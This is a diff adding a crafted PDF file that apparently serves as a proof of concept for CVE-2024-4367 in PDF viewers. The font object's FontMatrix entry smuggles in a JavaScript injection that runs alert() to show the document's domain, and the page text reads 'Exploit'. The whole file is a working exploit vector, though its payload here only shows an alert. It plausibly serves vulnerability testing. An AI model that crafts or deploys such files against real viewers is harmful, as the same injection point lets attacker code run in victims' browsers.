@@ -1,0 +1,90 @@
+%PDF-1.4
+%‚„œ”
+1 0 obj
+<<
+/Type /Catalog
+/Pages 2 0 R
+/OpenAction [3 0 R /Fit]
+>>
+endobj
+2 0 obj
+<<
+/Type /Pages
+/Kids [3 0 R]
+/Count 1
+>>
+endobj
+3 0 obj
+<<
+/Type /Page
+/Parent 2 0 R
+/MediaBox [0 0 612 792]
+/Contents 4 0 R
+/Resources <<
+/Font <<
+/F1 5 0 R
+>>
+>>
+>>
+endobj
+4 0 obj
+<<
+/Length 40 >>
+stream
+BT
+/F1 12 Tf
+100 700 Td
+(Exploit) Tj
+ET
+
+endstream
+endobj
+5 0 obj
+<<
+/Type /Font
+/Subtype /Type1
+/BaseFont /Helvetica
+/Encoding /WinAnsiEncoding
+/FontMatrix [0.001 0 0 0.001 0 (1\);
+alert\('CVE-2024-4367 CONFIRMED on domain: ' + document.domain\)
+//)]
+/FirstChar 32
+/LastChar 126
+/Widths 6 0 R
+/FontDescriptor 7 0 R
+>>
+endobj
+6 0 obj
+[500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500 500]
+endobj
+7 0 obj
+<<
+/Type /FontDescriptor
+/FontName /Helvetica
+/Flags 32
+/ItalicAngle 0
+/Ascent 718
+/Descent -207
+/CapHeight 718
+/StemV 88
+/FontBBox [-166 -225 1000 931]
+>>
+endobj
+xref
+0 8
+0000000000 65535 f 
+0000000015 00000 n 
+0000000089 00000 n 
+0000000146 00000 n 
+0000000272 00000 n 
+0000000362 00000 n 
+0000000630 00000 n 
+0000001027 00000 n 
+trailer
+<<
+/Size 8
+/Root 1 0 R
+>>
+startxref
+1198
+%%EOF
